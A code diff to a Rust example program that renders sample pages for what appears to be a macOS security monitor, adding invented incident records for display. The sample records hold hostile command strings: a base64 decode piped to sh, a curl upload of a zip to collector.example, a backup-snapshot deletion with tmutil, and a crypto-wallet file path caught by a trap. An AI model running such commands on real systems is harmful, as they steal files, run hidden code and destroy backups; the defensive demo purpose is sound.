@@ -3,7 +3,9 @@
 //!
 //!   cargo run --example pages -- FOLDER
 use ronde::checks::JOBS;
+use ronde::checks::behaviour::Behaviour;
 use ronde::filter::Filter;
+use ronde::incident::{Culprit, Incident, Kind};
 use ronde::lists::Update;
 use ronde::page::desk::{Contact, Desk, Switches, Trust, Watch};
 use ronde::round::{Round, Severity, Status};
@@ -31,6 +33,36 @@ fn contact(id: &str, name: &str, author: (&str, &str), trust: Trust, remotes: &[
     }
 }
 
+/// Three invented events: a thief in a trap, a doubtful act, and an attack that waits for an answer.
+fn journal() -> Vec<Incident> {
+    let ago = |hours| jiff::Timestamp::now() - jiff::SignedDuration::from_hours(hours);
+    let event = |behaviour, hours, program: &str, details: &[&str]| Incident {
+        at: ago(hours),
+        settled: true,
+        ..Incident::new(
+            Kind::Behaviour(behaviour),
+            vec![Culprit { program: program.into(), paused: Vec::new() }],
+            details.iter().map(|detail| (*detail).to_owned()).collect(),
+        )
+    };
+    let reported = Incident {
+        settled: false,
+        ..event(Behaviour::BackupLoss, 4, "/usr/bin/tmutil", &["/usr/bin/tmutil deletelocalsnapshots /"])
+    };
+    let chain =
+        ["1. /bin/sh -c echo … | base64 -D | sh", "2. /usr/bin/curl -F f=@/tmp/out.zip https://collector.example"];
+    vec![
+        event(Behaviour::Chain, 52, "/bin/sh", &chain),
+        event(
+            Behaviour::Trap,
+            27,
+            "/usr/bin/osascript",
+            &["~/Library/Application Support/Coinomi/wallets/default_wallet"],
+        ),
+        reported,
+    ]
+}
+
 fn desk() -> Desk {
     // Addresses kept for documentation: they belong to nobody.
     let known = ("Example Software Ltd", "Example Software Ltd");
@@ -50,12 +82,27 @@ fn desk() -> Desk {
         refused: Vec::new(),
         contacts,
         isolated: serde_json::from_value(isolated).unwrap_or_default(),
-        journal: Vec::new(),
-        switches: Switches { watch: true, login: true, pause: true, isolate: true, copies: false, lists: true },
+        journal: journal(),
+        switches: Switches {
+            watch: true,
+            login: true,
+            pause: true,
+            isolate: true,
+            copies: false,
+            lists: true,
+            sites: true,
+            updates: true,
+            traps: true,
+        },
         lists: Some(Update {
             done: Some(jiff::Timestamp::now() - jiff::SignedDuration::from_hours(1)),
             ..Update::default()
         }),
+        sites: Update { done: Some(jiff::Timestamp::now() - jiff::SignedDuration::from_hours(5)), ..Update::default() },
+        search: Update::default(),
+        newer: None,
+        known_sites: 903_512,
+        traps: 7,
         filter: Filter::On,
         is_new: false,
         is_in_place: true,
@@ -77,7 +124,7 @@ fn clear() -> Round {
 fn main() -> Result<(), Box<dyn Error>> {
     let folder = std::env::args().nth(1).ok_or("pages FOLDER")?;
     fs::create_dir_all(&folder)?;
-    let new = Desk { is_new: true, watch: Watch::Off, ..desk() };
+    let new = Desk { is_new: true, watch: Watch::Off, traps: 0, ..desk() };
     let running = |done| Desk { progress: Some(JOBS.iter().take(done).map(|job| job.name).collect()), ..desk() };
     let mut alert = sample::round();
     alert.sample = false;
@@ -86,6 +133,7 @@ fn main() -> Result<(), Box<dyn Error>> {
         ("clear".to_owned(), clear(), desk()),
         ("alert".to_owned(), alert, desk()),
         ("without-clamav".to_owned(), clear(), Desk { lists: None, ..desk() }),
+        ("newer".to_owned(), clear(), Desk { newer: Some("0.8.0".to_owned()), ..desk() }),
         ("welcome".to_owned(), nothing(), new),
     ];
     states.extend((0..=JOBS.len()).map(|done| (format!("running-{done}"), nothing(), running(done))));
